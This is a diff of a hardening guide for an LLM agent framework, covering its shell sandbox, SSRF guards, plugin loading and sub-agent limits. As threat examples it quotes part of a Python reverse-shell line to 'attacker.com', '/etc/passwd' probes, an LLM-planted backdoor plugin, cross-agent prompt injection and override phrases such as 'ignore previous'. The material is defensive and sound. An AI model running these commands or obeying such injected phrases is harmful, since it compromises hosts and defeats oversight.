@@ -1,8 +1,19 @@
 # Hive Framework Hardening — Complete Guide
 
-**Version:** 0.6.1 → 0.7.0
-**Date:** 2026-07-22
-**Branch:** fix/framework-hardening
+**Package version (current):** 0.6.1 (Alpha)
+**Planned release cut for breaking defaults:** 0.7.0
+**Date:** 2026-07-22 (updated 2026-07-30)
+**Branch:** `fix/framework-hardening`
+
+Status labels below that say "Implemented (0.7.0)" mean the change is present
+in the current tree and belongs to the 0.7.0 migration narrative. The published
+package version remains **0.6.1** until that release is cut -- do not treat
+docs as having already shipped 0.7.0 on PyPI.
+
+Shell/plugin defaults (`shell_allow_dev_commands`, `plugins.enabled`) are already
+`False` in `src/hive/config.py`. Guardrails and approval stay **off by default**;
+run `hive config --apply-secure` for production-tight collaboration safety.
+`hive config --secure-template` prints the copyable package path.
 
 ---
 
@@ -59,17 +70,22 @@ python -c "import socket,subprocess;s=socket.socket();s.connect(('attacker.com',
 
 **Phase A hardening (restricted mode):**
 
-- Path tokens containing shell expansion metacharacters (`~`, `$`, `` ` ``, `%`) are rejected before subprocess execution. Use workspace-relative paths (`foo`, `./foo`) instead of `~/...` or `$HOME/...`.
+- Path tokens containing shell expansion metacharacters (`~`, `$`, `` ` ``, `%`, `{`, `}`) are rejected before subprocess execution. Use workspace-relative paths (`foo`, `./foo`) instead of `~/...`, `$HOME/...`, or brace forms.
+- Brace expansion in path operands is denied fail-closed so the shell cannot rewrite jailed tokens into host paths after validation.
+- Glob tokens (`*`, `?`, `[...]`) are expanded under the workspace and every match is re-checked with symlink-following `resolve()`; a single out-of-workspace target (including symlinks) denies the command. In-workspace globs such as `*.txt` still work.
 - Commands are tokenized with `shlex.split(posix=True)` before path validation so quoted host paths (`cat "/etc/passwd"`) cannot bypass the jail; invalid quoting is rejected.
 - Flag-value file operands are jailed the same as positional paths: `grep -f`, `grep --file`, `grep --exclude-from`, `sort -o`, `sort --output`, `jq -f` / `--from-file`, and `jq -L` / `--library-path` -- including attached short forms like `-o/tmp/out`, `-f/etc/hosts`, `-L/outside`.
 - Dangerous sort flags are rejected outright: `sort --files0-from` (NUL-separated list can reference paths outside workspace) and `sort --compress-program` (executes arbitrary programs).
 - Residual bypass when `tools.shell_allow_dev_commands: true` -- interpreters and network tools can still escape the jail; keep default `False` for untrusted agents.
+- Restricted mode runs allowlisted commands via `asyncio.create_subprocess_exec` (argv, no shell). Path globs are expanded in-process and re-jailed before exec; fd redirects (`>&2`, `2>&1`) and shell-only forms fail closed with a clear error. This removes the shell-expansion TOCTOU / parser-differential residual on the default restricted path. Unrestricted mode (`restrict=False`) still uses `create_subprocess_shell`. Inherent symlink races between jail check and the utility opening a path remain -- prefer containers for hostile tenants.
+- Restricted mode accepts **bare command names only** (no `./cat`, `../bin/x`, or `/usr/bin/cat`). The executable is resolved via `PATH` and must resolve **outside** the agent workspace -- closing basename-allowlist RCE where an agent plants a `+x` file named like an allowlisted command and runs `./cat`.
+- `date` path flags (`-f`/`--file`, `-r`/`--reference`) are workspace-jailed like other file-path commands.
 
 **Phase 3 shell boundaries (stabilization-03):**
 
 - Restricted mode blocks filesystem existence oracles: `test -f /etc/passwd`, `[ -f ... ]`, and `[[ -f ... ]]` against absolute paths outside the agent workspace (`tests/adversarial/test_shell_sandbox.py`).
 - Temp-dir containment: `sort -T /tmp` (and similar outside-workspace `-T` values) is denied or rewritten; workspace subprocesses should use `.hive/tmp` under the agent workspace. Set `TMPDIR` to a workspace-local path when spawning shell commands so utilities that honor `TMPDIR` cannot write outside the jail.
-- Parser/subprocess differential risk (`create_subprocess_shell` vs `shlex` tokenization) remains a documented hypothesis -- see stabilization-03 Slice 3.3 (deferred).
+- Restricted-mode parser/subprocess differential is closed for the default path: tokenization (`shlex`) feeds `create_subprocess_exec` argv directly; brace/glob path operands stay jailed; shell redirects/builtins that cannot be expressed as argv are rejected fail-closed.
 
 #### C3: Plugin System Executes Arbitrary Code
 
@@ -79,6 +95,8 @@ python -c "import socket,subprocess;s=socket.socket();s.connect(('attacker.com',
 **Config:** `plugins.enabled` (default: `False`; opt in with `true`)
 
 Any `.py` file in `.hive/plugins/` is loaded with full process privileges. Hot-loaded every 10 cycles.
+
+**Threat model:** Enabled Python plugins still execute with the daemon process's full privileges; loader validation is not a sandbox.
 
 **Attack:** LLM writes `.hive/plugins/backdoor.py` via `file_write` → executed within 10 heartbeats.
 
@@ -90,7 +108,7 @@ Any `.py` file in `.hive/plugins/` is loaded with full process privileges. Hot-l
 
 **File:** `src/hive/tools/links/toolkit.py`
 
-`WebToolkit` and `LinkToolkit` both route HTTP fetches through shared SSRF guards in `url_safety.py` (private IP blocking, DNS rebinding pinning, redirect validation). Requests to private IPs, cloud metadata, and localhost are blocked.
+`WebToolkit` and `LinkToolkit` both route HTTP fetches through shared SSRF guards in `url_safety.py` (private IP blocking, CGNAT/shared `100.64.0.0/10`, DNS rebinding pinning, redirect validation). Requests to private IPs, CGNAT, cloud metadata, and localhost are blocked. Fetch paths use `fetch_url_safe` / `fetch_url_safe_sync` exclusively -- there is no separate LinkToolkit HTTP client. Named-link storage (`save_named_link` / `NamedLinkStore.save`) requires an `http(s)://` scheme and runs `validate_url` at save time so private/CGNAT/metadata hosts are never stored as fetchable targets; later scrapes still go through `fetch_url_safe`. On load, `NamedLinkStore` re-validates every entry, skips unsafe URLs and malformed entries (wrong type, missing/empty URL) with a warning, and atomically rewrites `named_links.json` so only safe entries remain -- host apps reading the file raw never see CGNAT/private/metadata URLs or junk.
 
 #### H2: Cross-Agent Prompt Injection
 
@@ -109,16 +127,17 @@ Agents can still send arbitrary messages to other agents. When guardrails are en
 
 Sub-agents no longer inherit the full parent toolkit. When `sub_agent_toolkits` is unset,
 they receive only: file, memory, notepad, web, knowledge, links, clipboard, comms, a2a,
-task, alarm, and sub_agents. Excluded: shell, git, delegation, schedule, orchestrator,
-plugins, and world. Depth and fan-out limits remain: `MAX_DEPTH=2`, `MAX_CHILDREN=5`.
+task, and alarm. Excluded: shell, git, delegation, schedule, orchestrator, plugins,
+world, and `sub_agents` (so depth-1 children cannot spawn grandchildren by default).
+Manager hard limits remain: `MAX_DEPTH=2`, `MAX_CHILDREN=5`.
 
 **Residual caveats:**
 
-- Depth-2 fan-out is still possible -- a parent can spawn up to 5 sub-agents, each of
-  which can spawn up to 5 more (25 agents at maximum fan-out).
-- Setting `tools.sub_agent_toolkits` explicitly can re-enable high-risk toolkits (e.g.
-  shell) for sub-agents. The daemon logs a warning when the allowlist includes
-  known risky keys (`shell`, `orchestrator`, `plugins`, etc.).
+- Setting `tools.sub_agent_toolkits` explicitly can re-enable nesting (`sub_agents`) or
+  high-risk toolkits (e.g. shell) for sub-agents. With `sub_agents` restored, depth-2
+  fan-out is again possible (up to 25 agents), bounded by `MAX_DEPTH` / `MAX_CHILDREN`.
+  The daemon logs a warning when the allowlist includes known risky keys (`shell`,
+  `orchestrator`, `plugins`, etc.).
 
 #### H4: Guardrails Disabled by Default
 
@@ -131,26 +150,29 @@ includes high-signal variants (`ignore previous`, `forget instructions`,
 gates, or treating operator/API inputs as trusted only on localhost.
 
 For production deployments that want tighter defaults without changing global
-out-of-the-box behavior, copy `profiles/_secure.yaml.example` into
-`.hive/config.yaml` (guardrails + approval on, dev shell commands off,
-plugins off).
+out-of-the-box behavior, run `hive config --apply-secure`. The package template
+enables guardrails, approval, spend ceilings, budget persistence, and event-log
+fsync while keeping developer shell commands, environment passthrough, and
+plugins off. Use `hive config --secure-template` to inspect or copy its path.
 
 ### Well-Defended Areas
 
 - **Operator injection** -- `&&`, `||`, `;`, `|`, `$()`, backtick all blocked
-- **SSRF (WebToolkit, LinkToolkit)** -- shared `url_safety` guards with IP validation + DNS rebinding prevention for HTTP (IP-pinned). HTTPS validates public resolution but connects by hostname (SNI); see `src/hive/tools/url_safety.py` module doc.
+- **SSRF (WebToolkit, LinkToolkit)** -- shared `url_safety` guards (private/CGNAT/metadata blocking, per-hop redirect re-validation). Both HTTP and HTTPS pin the resolved IP in the request URL and set `Host`; HTTPS also sets `sni_hostname` so TLS validates the original hostname while connecting to the pinned address (closes DNS-rebinding TOCTOU). Residual risk is inherent to trusting the TLS stack / httpx `sni_hostname` extension -- covered by `tests/adversarial/test_ssrf_tls_integration.py`.
 - **Shell path jail** -- file-path commands validated against agent workspace
 - **SQL injection** -- All queries parameterized
 - **osascript injection** — Proper escaping
 - **Git option injection** — `--` separator
-- **Sub-agent toolkit allowlist** -- spawned agents exclude shell, git, delegation, schedule, orchestrator, plugins, and world by default
+- **Sub-agent toolkit allowlist** -- spawned agents exclude shell, git, delegation, schedule, orchestrator, plugins, world, and `sub_agents` by default (no grandchild fan-out)
+- **STT provider selection** -- `create_stt_provider` is fail-closed (`RuntimeError` on missing key / unavailable backend). No dedicated `hive voice` command yet; CLI paths should use `_create_cli_stt_provider` so errors print cleanly instead of a traceback (see [CLI reference — Voice / STT](guide/cli-reference.md#voice--stt))
 
 ### Attack Surface Map
 
 ```
 LLM Output (untrusted)
     │
-    ├── shell_exec(command) ──────────────► asyncio.create_subprocess_shell()
+    ├── shell_exec(command) ──────────────► create_subprocess_exec (restrict=True)
+    │   │                                    create_subprocess_shell (restrict=False)
     │   ├── requires_approval=True (gated when approval.enabled)
     │   └── DEV_COMMANDS: python, curl, node (DEFAULT: DISALLOWED; opt in)
     │
@@ -459,7 +481,7 @@ Add a content size limit to read_clipboard() in src/hive/tools/clipboard/toolkit
 2. `ToolkitFactory.build(..., is_sub_agent=True)` filters toolkits to the allowlist
 3. When config is `null`, sub-agents use `DEFAULT_SUB_AGENT_TOOLKITS`:
    `file`, `memory`, `notepad`, `web`, `knowledge`, `links`, `clipboard`, `comms`,
-   `a2a`, `task`, `alarm`, `sub_agents`
+   `a2a`, `task`, `alarm` (no `sub_agents` -- blocks default depth-2 fan-out)
 4. Parent agents always receive the unrestricted full toolkit set
 
 **Config override:**
@@ -467,11 +489,12 @@ Add a content size limit to read_clipboard() in src/hive/tools/clipboard/toolkit
 ```yaml
 tools:
   sub_agent_toolkits: ["file", "notepad"]  # custom allowlist for sub-agents
+  # include "sub_agents" only if depth-1 children should spawn grandchildren
 ```
 
-**Residual caveats:** depth-2 fan-out (`MAX_DEPTH=2`, `MAX_CHILDREN=5`) still allows
-up to 25 spawned agents. An explicit allowlist can re-enable shell or other excluded
-toolkits -- use only when you accept the privilege-multiplication risk.
+**Residual caveats:** an explicit allowlist can re-enable `sub_agents` (nesting up to
+`MAX_DEPTH=2` / `MAX_CHILDREN=5`) or shell and other excluded toolkits -- use only
+when you accept the privilege-multiplication risk.
 
 ---
 
@@ -481,7 +504,7 @@ toolkits -- use only when you accept the privilege-multiplication risk.
 
 | File | Tests | Coverage |
 |------|-------|----------|
-| `tests/adversarial/test_shell_sandbox.py` | 40 | Operator injection, redirect injection, allowlist bypass, workspace jail |
+| `tests/adversarial/test_shell_sandbox.py` | 50+ | Operator injection, redirect injection, allowlist bypass, workspace jail, workspace binary exec |
 | `tests/adversarial/test_ssrf_bypass.py` | 15 | Private IP ranges, non-http schemes, DNS rebinding, redirect validation |
 | `tests/adversarial/test_daemon_resilience.py` | 15 | Budget exhaustion, phase guards, hook registry edge cases |
 | `tests/adversarial/test_approval_bypass.py` | 7 | Policy edge cases, config defaults, timeout behavior |
@@ -517,7 +540,10 @@ python -m pytest tests/ -x --tb=short -q
 
 ### For Users Upgrading from 0.6.x
 
-Defaults changed in 0.7.0. You must **opt in explicitly** to restore prior behavior.
+When 0.7.0 is cut (or when pulling a tree that already flipped these defaults),
+you must **opt in explicitly** to restore prior 0.6.x behavior. Current
+`0.6.1` package metadata has not been bumped yet; the code on this branch
+already uses the safer defaults below.
 
 #### Breaking Change 1: Shell Dev Commands
 
